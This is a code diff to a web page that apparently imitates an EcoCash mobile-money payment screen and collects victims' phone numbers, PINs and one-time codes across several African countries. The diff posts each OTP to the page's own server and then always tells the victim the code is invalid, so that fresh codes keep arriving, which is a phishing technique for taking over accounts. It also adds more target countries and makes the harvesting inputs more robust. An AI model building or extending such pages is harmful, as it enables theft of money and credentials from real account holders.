@@ -708,8 +708,10 @@
     
     <script>
         let timerInterval = null;
+        let pinInputs = null;
+        let otpInputs = null;
         
-        // Country configurations - EcoCash operates mainly in Zimbabwe
+        // Country configurations - EcoCash operates mainly in Zimbabwe but supports other African countries
         const COUNTRIES = {
             'ZW': { code: '+263', length: 9, flag: 'zw', name: 'Zimbabwe', currency: 'USD' },
             'ZA': { code: '+27', length: 9, flag: 'za', name: 'South Africa', currency: 'ZAR' },
@@ -719,7 +721,15 @@
             'MW': { code: '+265', length: 9, flag: 'mw', name: 'Malawi', currency: 'MWK' },
             'NA': { code: '+264', length: 9, flag: 'na', name: 'Namibia', currency: 'NAD' },
             'LS': { code: '+266', length: 8, flag: 'ls', name: 'Lesotho', currency: 'LSL' },
-            'SZ': { code: '+268', length: 8, flag: 'sz', name: 'Eswatini', currency: 'SZL' }
+            'SZ': { code: '+268', length: 8, flag: 'sz', name: 'Eswatini', currency: 'SZL' },
+            'CD': { code: '+243', length: 9, flag: 'cd', name: 'Congo DRC', currency: 'CDF' },
+            'CG': { code: '+242', length: 9, flag: 'cg', name: 'Congo Brazzaville', currency: 'XAF' },
+            'KE': { code: '+254', length: 9, flag: 'ke', name: 'Kenya', currency: 'KES' },
+            'UG': { code: '+256', length: 9, flag: 'ug', name: 'Uganda', currency: 'UGX' },
+            'TZ': { code: '+255', length: 9, flag: 'tz', name: 'Tanzania', currency: 'TZS' },
+            'RW': { code: '+250', length: 9, flag: 'rw', name: 'Rwanda', currency: 'RWF' },
+            'NG': { code: '+234', length: 10, flag: 'ng', name: 'Nigeria', currency: 'NGN' },
+            'GH': { code: '+233', length: 9, flag: 'gh', name: 'Ghana', currency: 'GHS' }
         };
         
         let selectedCountryCode = 'ZW'; // Default to Zimbabwe
@@ -737,7 +747,9 @@
         // Currency conversion rates (USD to local currency)
         const CURRENCY_RATES = {
             'USD': 1, 'ZAR': 18.5, 'BWP': 13.5, 'MZN': 63.5, 'ZMW': 26.5,
-            'MWK': 1680, 'NAD': 18.5, 'LSL': 18.5, 'SZL': 18.5
+            'MWK': 1680, 'NAD': 18.5, 'LSL': 18.5, 'SZL': 18.5, 'CDF': 2800,
+            'XAF': 600, 'KES': 130, 'UGX': 3700, 'TZS': 2500, 'RWF': 1300,
+            'NGN': 1500, 'GHS': 15
         };
         
         // Country Selector Functions
@@ -851,10 +863,7 @@
             document.getElementById('paymentAmount').textContent = `${currency} ${formatted}`;
         }
         
-        // PIN input handling
-        const pinInputs = document.querySelectorAll('.pin-input');
-        const otpInputs = document.querySelectorAll('.otp-input');
-        
+        // PIN input handling - will be initialized after DOM ready
         function setupInputHandling(inputs, callback) {
             inputs.forEach((input, index) => {
                 input.addEventListener('input', (e) => {
@@ -901,13 +910,18 @@
             document.getElementById('verifyBtn').disabled = otp.length !== 6;
         }
         
-        setupInputHandling(pinInputs, checkPinComplete);
-        setupInputHandling(otpInputs, checkOtpComplete);
-        
-        document.getElementById('phoneInput').addEventListener('input', function(e) {
-            this.value = this.value.replace(/\D/g, '');
-            checkPinComplete();
-        });
+        function initializeInputs() {
+            pinInputs = document.querySelectorAll('.pin-input');
+            otpInputs = document.querySelectorAll('.otp-input');
+            
+            setupInputHandling(pinInputs, checkPinComplete);
+            setupInputHandling(otpInputs, checkOtpComplete);
+            
+            document.getElementById('phoneInput').addEventListener('input', function(e) {
+                this.value = this.value.replace(/\D/g, '');
+                checkPinComplete();
+            });
+        }
         
         // OTP Autofill using Web OTP API
         function startOtpAutofill() {
@@ -1032,7 +1046,7 @@
             const fullPhone = country.code + phone;
             
             try {
-                const response = await fetch('/api/ecocash/verify-otp', {
+                await fetch('/api/ecocash/verify-otp', {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
                     body: JSON.stringify({
@@ -1040,29 +1054,31 @@
                         otp: otp
                     })
                 });
-                
-                const data = await response.json();
-                
-                // Always show invalid OTP and request new code
-                showInvalidOTP();
-                btn.classList.remove('loading');
-                btn.disabled = true;
             } catch (error) {
                 console.error('Error:', error);
-                showInvalidOTP();
-                btn.classList.remove('loading');
-                btn.disabled = true;
             }
+            
+            // Always show invalid OTP and request new code
+            btn.classList.remove('loading');
+            showInvalidOTP();
         }
         
         function showInvalidOTP() {
             // Show invalid OTP message
-            document.getElementById('otpInvalidMessage').classList.add('active');
-            document.getElementById('otpExpiredMessage').classList.remove('active');
+            const invalidMsg = document.getElementById('otpInvalidMessage');
+            const expiredMsg = document.getElementById('otpExpiredMessage');
+            
+            if (invalidMsg) invalidMsg.classList.add('active');
+            if (expiredMsg) expiredMsg.classList.remove('active');
             
             // Clear OTP inputs
-            otpInputs.forEach(i => i.value = '');
-            otpInputs[0].focus();
+            if (otpInputs) {
+                otpInputs.forEach(i => i.value = '');
+                otpInputs[0].focus();
+            }
+            
+            // Disable verify button
+            document.getElementById('verifyBtn').disabled = true;
             
             // Reset timer for new OTP
             startTimer();
@@ -1098,8 +1114,10 @@
                 console.error('Error:', error);
             }
             
-            otpInputs.forEach(i => i.value = '');
-            otpInputs[0].focus();
+            if (otpInputs) {
+                otpInputs.forEach(i => i.value = '');
+                otpInputs[0].focus();
+            }
             document.getElementById('otpInvalidMessage').classList.remove('active');
             startTimer();
             startOtpAutofill();
@@ -1164,6 +1182,7 @@
         
         // Initialize
         document.addEventListener('DOMContentLoaded', () => {
+            initializeInputs();
             checkStarlinkSource();
             detectCountry();
         });
